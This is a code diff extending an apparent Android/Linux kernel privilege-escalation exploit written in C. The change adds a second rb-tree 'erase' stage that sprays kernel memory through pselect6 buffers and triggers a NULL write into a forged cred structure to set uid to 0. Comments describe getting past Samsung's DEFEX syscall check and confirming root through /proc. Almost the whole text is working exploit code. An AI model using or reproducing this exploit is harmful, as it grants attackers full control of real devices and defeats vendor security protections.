@@ -150,6 +150,9 @@ static volatile int g_t2_go, g_t2_owns_m1, g_t2_done, g_t2_ret;
 static volatile int g_w_owns_bf, g_w_owns_m2, g_w_queued, g_w_returned, g_w_ret;
 static volatile uint64_t g_fx2_bits, g_fx2_cred;
 static volatile int g_fx2_go, g_fx2_ok, g_fx2_uid = -12345;
+static volatile int g_fx_phase = 1;   /* ★A366: 1=装 cred，2=NULL 写 fake_cred+4 */
+static volatile int g_fx2_go2, g_fx2_ok2;
+static volatile uint64_t g_fx_bits;
 static volatile int g_stamp_go, g_w_stamped, g_stamp_ret, g_stamp_errno, g_stamp_rr;
 /* ★A173: rt_sigreturn 512B FP/SIMD 喷涂载体（sigframe.vregs 在 user uc+0x1e0） */
 static int g_sig_fill = 0;
@@ -1610,6 +1613,7 @@ static void stamp_waiter(void)
         int k;
         if (!fs || !g_task) { free(fs); return; }
         if (getenv("G12_FX1_TASKREL")) target = (uint64_t)g_task + (uint64_t)strtoull(getenv("G12_FX1_TASKREL"), NULL, 0);
+        if (g_fx_phase == 2) target = (uint64_t)(bits + 0xc0) + 4ULL;   /* ★A366 phase2：NULL 写 fake_cred+4 ⇒ uid=0 */
         else if (getenv("G12_FX1_TARGET_REL")) target = g_text + (uint64_t)strtoull(getenv("G12_FX1_TARGET_REL"), NULL, 0);
         else if (getenv("G12_FX1_TARGET")) target = (uint64_t)strtoull(getenv("G12_FX1_TARGET"), NULL, 0);
         if (!target) { free(fs); return; }
@@ -1629,7 +1633,7 @@ static void stamp_waiter(void)
               long r = syscall(SYS_pselect6, (int)nfds, fs, fs + szf, fs + 2 * szf, &tv0, (void *)0);
               g_stamp_ret = (r < 0) ? -errno : (int)r; g_stamp_errno = errno;
           } }
-        g_fx2_bits = bits; g_fx2_cred = child;
+        g_fx2_bits = bits; g_fx2_cred = child; g_fx_bits = bits;
         g_w_stamped = 1; __sync_synchronize();
         free(fs);
         return;
@@ -1698,8 +1702,8 @@ static void stamp_waiter(void)
         /* ---- waiter->tree（bits+0x08 = waiter+0x00）---- */
         *(uint64_t *)(fs + 0x08) = (target - 8) | (getenv("G12_FX1_BLACK") ? 1ULL : 0ULL);
         /* ★A306: __rb_is_black(pc) = pc&1；RED(0) 跳过 ____rb_erase_color，BLACK(1) 会进再平衡（用来换"先写后崩"的时序）*/
-        *(uint64_t *)(fs + 0x10) = getenv("G12_FX1_CHILD_OFF")   /* ★A325: child（写进 target 的值） */
-            ? (bits + (uint64_t)strtoull(getenv("G12_FX1_CHILD_OFF"), NULL, 0)) : 0;
+        *(uint64_t *)(fs + 0x10) = (g_fx_phase == 2) ? 0 :                 /* phase2：NULL 写 */
+            (getenv("G12_FX1_CHILD_OFF") ? (bits + (uint64_t)strtoull(getenv("G12_FX1_CHILD_OFF"), NULL, 0)) : 0);
         *(uint64_t *)(fs + 0x18) = 0;                  /* rb_left   = 0 */
         /* ---- waiter->pi_tree 清空 ---- */
         *(uint64_t *)(fs + 0x20) = 0; *(uint64_t *)(fs + 0x28) = 0; *(uint64_t *)(fs + 0x30) = 0;
@@ -2589,7 +2593,29 @@ static void *w_thr(void *a)
                 }
                 { int _lf = open("/sdcard/gl_w.txt", O_WRONLY | O_CREAT | O_APPEND, 0644);
                   if (_lf >= 0) { const char *_m2 = "got_go,resprayed\n"; write(_lf, _m2, 19); fsync(_lf); close(_lf); } }
-                g_fx2_ok = 1; __sync_synchronize();          /* 告诉 main：uid 已清零 */
+                if (getenv("G12_FX_TWO_ERASE")) {   /* ★A366: 等第二次触发前的重喷请求 */
+                    /* 说明：ok2 置位后由 main 打第二发，然后 main 设置 g_fx2_uid；
+                     * 本线程随后（下方原有逻辑）读 /proc 取证 */
+                    int _w3; g_fx2_ok = 1; __sync_synchronize();
+                    for (_w3 = 0; _w3 < 500000 && !g_fx2_go2; _w3++) __asm__ __volatile__("yield" ::: "memory");
+                    g_fx_phase = 2;
+                    /* 用 phase2 payload 重喷一次（FX1 的 stamp 会读 g_fx_phase） */
+                    { long _nf2 = 320; size_t _sz2 = 40;
+                      unsigned char *_z2b = (unsigned char *)calloc(1, _sz2 * 3);
+                      if (_z2b) { int _r3; struct timeval _tv2; _tv2.tv_sec = 0; _tv2.tv_usec = 0;
+                          /* 复刻 FX1 的写入：只填 tree 字段（parent=bits+0xbc, child=0） */
+                          *(uint64_t *)(_z2b + 0x08) = (uint64_t)(g_fx_bits + 0xc0) + 4ULL - 8ULL;
+                          *(uint64_t *)(_z2b + 0x10) = 0;
+                          *(uint64_t *)(_z2b + 0x18) = 0;
+                          *(uint64_t *)(_z2b + 0x38) = (uint64_t)g_task;
+                          *(uint64_t *)(_z2b + 0x40) = g_fx_bits + 0x50;
+                          *(uint32_t *)(_z2b + 0x48) = 110;
+                          *(uint64_t *)(_z2b + 0x68) = g_fx_bits + 0x08;
+                          for (_r3 = 0; _r3 < 1; _r3++)
+                              syscall(SYS_pselect6, (int)_nf2, _z2b, _z2b + _sz2, _z2b + 2 * _sz2, &_tv2, (void *)0);
+                          free(_z2b); }
+                      g_fx2_ok2 = 1; __sync_synchronize(); }
+                } else { g_fx2_ok = 1; __sync_synchronize(); }
                 { int _w2; (void)_w2;
                   /* ★A343: DEFEX 挂在 defex_syscall_enter ⇒ main **不能再发任何 syscall**（连 getuid 也会爆）
                    * ⇒ 由 W（凭据未变）读 main 的 /proc/<pid>/status 取证 */
@@ -3120,6 +3146,16 @@ static int run_stage(uint64_t pc, uint64_t right)
                                         * ⇒ 先放行 W 补喷、等它就绪，只调一次 getuid()，然后纯自旋 */
             int _i2; g_fx2_go = 1; __sync_synchronize();
             for (_i2 = 0; _i2 < 3000 && !g_fx2_ok; _i2++) { long _k2; for (_k2 = 0; _k2 < 20000; _k2++) __asm__ __volatile__("yield" ::: "memory"); }
+            if (getenv("G12_FX_TWO_ERASE")) {   /* ★A366: 第二次 erase —— NULL 写 fake_cred+4 ⇒ uid=0 */
+                int _i5; struct { unsigned int size, policy; unsigned long long flags; int nice;
+                       unsigned int priority; unsigned long long rt, dl, period; } _sa4;
+                g_fx2_go2 = 1; __sync_synchronize();
+                for (_i5 = 0; _i5 < 3000 && !g_fx2_ok2; _i5++) { long _k5; for (_k5 = 0; _k5 < 20000; _k5++) __asm__ __volatile__("yield" ::: "memory"); }
+                memset(&_sa4, 0, sizeof _sa4);
+                _sa4.size = (unsigned int)sizeof _sa4; _sa4.policy = 3;
+                _sa4.nice = getenv("G12_WALK_NICE") ? atoi(getenv("G12_WALK_NICE")) : 19;
+                syscall(274, (int)g_tid_w, &_sa4, 0);
+            }
             g_fx2_uid = -4242;   /* ★A343: 不再 syscall（DEFEX 在 syscall 入口就检查）；由 W 读 /proc 取证 */
             __sync_synchronize();
             for (;;) __asm__ __volatile__("yield" ::: "memory");
